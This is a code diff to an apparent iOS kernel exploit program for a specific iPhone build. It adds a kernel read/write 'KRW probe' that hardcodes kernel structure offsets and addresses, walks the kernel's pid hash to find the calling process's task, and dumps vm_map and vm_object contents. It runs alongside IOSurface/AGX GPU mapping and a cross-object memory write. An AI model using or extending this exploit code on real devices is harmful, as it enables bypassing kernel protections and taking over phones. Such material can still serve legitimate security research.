@@ -46,6 +46,8 @@
 #import <mach/mach.h>
 #import <mach/vm_region.h>
 
+#import "krw/krw.h"
+
 static void L(NSString *fmt, ...);
 
 // IOSurfaceAccelerator probe.  The F1 surface declares a 4 GiB header region
@@ -430,6 +432,8 @@ static uint32_t create_surface(io_connect_t conn, NSString *xml, const char *tag
     return kr == KERN_SUCCESS ? sid : 0;
 }
 
+static uint64_t g_agx_out10;
+
 // AGX accelerator selector 8, type 0x82: build a GPU resource from an IOSurface.
 // out+0x00 = GPU VA of the resource, out+0x28 = resource length/span.
 static uint64_t agx_map(uint32_t sid, uint64_t *span, io_connect_t *out_ac) {
@@ -471,6 +475,7 @@ static uint64_t agx_map(uint32_t sid, uint64_t *span, io_connect_t *out_ac) {
     uint64_t ga = rd64(out + 0x00);
     uint64_t sp = rd64(out + 0x28);
     uint64_t obj = rd64(out + 0x10);
+    g_agx_out10 = obj;
     L(@"[AGX] sel8=0x%x gpuVA=0x%llx span=0x%llx out10=0x%llx out18=0x%llx",
       kr, ga, sp, obj, rd64(out + 0x18));
     if (obj) {
@@ -813,6 +818,150 @@ static void metal_cross_object_write(IOSurfaceRef surf, uint64_t agx_va, uint64_
     L(@"[METAL] done");
 }
 
+// ================= Terminus KRW probe (stage 4 / 5 / 6) =================
+// iPhone14,2 24B119, kernelcache sha256 eca347bf...5561, static layout:
+//   task->map         = task + 0x28   (ptrauth-signed; low 56 bits are the VA)
+//   task->task_proc_ro= task + 0x3c8   (NOT the map: proc_ro->pr_task == task)
+//   proc->p_proc_ro   = proc + 0x18   ; proc_ro->pr_task = proc_ro + 0x08
+//   vm_map hdr        = map + 0x0     ; hdr.links.next = map + 0x0 (lara DB)
+//   vm_map hdr.nentries= map + 0x28   ; page_shift = map+0x2c ; lock = map+0x30
+//   vm_map_entry      : next +0x08, start +0x10, end +0x18, object +0x28
+#define KRW_TASK_MAP_OFF       0x28ULL
+#define KRW_TASK_PROC_RO_OFF   0x3c8ULL
+#define KRW_PROC_PROC_RO_OFF   0x18ULL
+#define KRW_PROC_RO_TASK_OFF   0x08ULL
+#define KRW_PROC_PID_OFF       0x60ULL
+#define KRW_SOCKET_PID_HASH_DESCRIPTOR 0xfffffff00adf42d8ULL
+
+#define MAP_HDR_LINKS_OFF 0x00ULL
+#define VME_START_OFF     0x10ULL
+#define VME_END_OFF       0x18ULL
+#define VME_OBJECT_OFF    0x28ULL
+#define VME_NEXT_OFF      0x08ULL
+
+static BOOL krw_is_kptr(uint64_t v) {
+    return v >= 0xfffffff000000000ULL;
+}
+
+// Same hash loop krw.m uses to find the caller's struct proc.
+static uint32_t krw_socket_pid_hash(uint32_t pid) {
+    pid ^= pid >> 16;
+    pid *= 0x7feb352dU;
+    pid ^= pid >> 15;
+    pid *= 0x846ca68bU;
+    pid ^= pid >> 16;
+    return pid;
+}
+
+static uint64_t current_task_via_krw(uint64_t slide) {
+    uint64_t desc = 0;
+    if (krw_kreadbuf(KRW_SOCKET_PID_HASH_DESCRIPTOR + slide, &desc, 8) != KRWStatusOK) {
+        L(@"[KRW] pid-hash descriptor read failed: %@", krw_last_error());
+        return 0;
+    }
+    unsigned shift = (unsigned)((desc >> 48) & 0xff);
+    if (shift < 32 || shift > 63) {
+        L(@"[KRW] pid-hash descriptor shift invalid: desc=0x%llx shift=%u", desc, shift);
+        return 0;
+    }
+    uint64_t mask = UINT64_MAX >> shift;
+    uint64_t hashTable = desc | 0x00ff000000000000ULL;
+    uint64_t index = krw_socket_pid_hash((uint32_t)getpid()) & mask;
+    if (mask < 7 || mask > UINT32_MAX || (mask & (mask + 1)) != 0 ||
+        index + 5 > mask) {
+        L(@"[KRW] pid hash geometry invalid mask=0x%llx index=0x%llx", mask, index);
+        return 0;
+    }
+    uint64_t link = 0;
+    if (krw_kreadbuf(hashTable + index * 8, &link, 8) != KRWStatusOK) {
+        L(@"[KRW] pid hash bucket read failed: %@", krw_last_error());
+        return 0;
+    }
+    uint64_t proc = 0;
+    for (unsigned depth = 0; depth < 16 && link; depth++) {
+        uint64_t pidWord = 0;
+        if (krw_kreadbuf(link - 0x40, &pidWord, 4) != KRWStatusOK) break;
+        if ((uint32_t)pidWord == (uint32_t)getpid()) {
+            proc = link - 0xa0;
+            break;
+        }
+        uint64_t next = 0;
+        if (krw_kreadbuf(link, &next, 8) != KRWStatusOK) break;
+        link = next;
+    }
+    if (!proc) {
+        L(@"[KRW] pid %d absent from its hash bucket", getpid());
+        return 0;
+    }
+    uint64_t procRO = 0, task = 0;
+    if (krw_kreadbuf(proc + KRW_PROC_PROC_RO_OFF, &procRO, 8) != KRWStatusOK ||
+        krw_kreadbuf(procRO + KRW_PROC_RO_TASK_OFF, &task, 8) != KRWStatusOK) {
+        L(@"[KRW] proc->ro->task read failed: %@", krw_last_error());
+        return 0;
+    }
+    L(@"[KRW] pid=%d proc=0x%llx proc_ro=0x%llx task=0x%llx",
+      getpid(), proc, procRO, task);
+    return task;
+}
+
+static void krw_probe_target(uint64_t target_va) {
+    L(@"[KRW] probe start target=0x%llx", target_va);
+    if (krw_init(NULL) != KRWStatusOK) {
+        L(@"[KRW] init failed: %@", krw_last_error());
+        return;
+    }
+    KRWInfo info = krw_info();
+    L(@"[KRW] base=0x%llx slide=0x%llx", info.kernelBase, info.kernelSlide);
+
+    uint64_t task = current_task_via_krw(info.kernelSlide);
+    if (!task) { krw_deinit(); return; }
+
+    uint64_t map = 0;
+    if (krw_kreadbuf(task + KRW_TASK_MAP_OFF, &map, 8) != KRWStatusOK ||
+        !krw_is_kptr(map)) {
+        L(@"[KRW] task->map read failed raw=0x%llx: %@", map, krw_last_error());
+        krw_deinit();
+        return;
+    }
+    L(@"[KRW] task=0x%llx map=0x%llx", task, map);
+
+    // hdr.links.next per offsets DB is map+0; fall back to map+8 if that slot
+    // does not hold a kernel pointer.
+    uint64_t linkOff = MAP_HDR_LINKS_OFF;
+    uint64_t head = 0;
+    krw_kreadbuf(map + linkOff, &head, 8);
+    if (!krw_is_kptr(head)) {
+        uint64_t alt = 0;
+        krw_kreadbuf(map + 0x8, &alt, 8);
+        if (krw_is_kptr(alt)) { linkOff = 0x8; head = alt; }
+    }
+    L(@"[KRW] map hdr.links.next@+0x%llx = 0x%llx", linkOff, head);
+
+    uint64_t entry = head;
+    for (int i = 0; i < 100000 && krw_is_kptr(entry); i++) {
+        if (entry == map + linkOff) break;
+        uint64_t start = 0, end = 0, obj = 0;
+        krw_kreadbuf(entry + VME_START_OFF, &start, 8);
+        krw_kreadbuf(entry + VME_END_OFF, &end, 8);
+        if (start <= target_va && target_va < end) {
+            krw_kreadbuf(entry + VME_OBJECT_OFF, &obj, 8);
+            L(@"[KRW] entry=0x%llx start=0x%llx end=0x%llx vme_object=0x%llx",
+              entry, start, end, obj);
+            if (krw_is_kptr(obj)) {
+                uint64_t w[8] = {0};
+                krw_kreadbuf(obj, w, sizeof(w));
+                L(@"[KRW] vm_object[0..7]=%llx %llx %llx %llx %llx %llx %llx %llx",
+                  w[0], w[1], w[2], w[3], w[4], w[5], w[6], w[7]);
+            }
+            break;
+        }
+        uint64_t next = 0;
+        krw_kreadbuf(entry + VME_NEXT_OFF, &next, 8);
+        entry = next;
+    }
+    krw_deinit();
+}
+
 static void run(void) {
     struct utsname un;
     uname(&un);
@@ -857,6 +1006,7 @@ static void run(void) {
     io_connect_t agx_conn = 0;
     uint64_t agx_va = agx_map(sid, &agx_span, &agx_conn);
 
+    krw_probe_target(g_agx_out10 ? g_agx_out10 : agx_va);
     metal_cross_object_write(surf, agx_va, agx_span);
 
     void *mp = malloc(0x400);
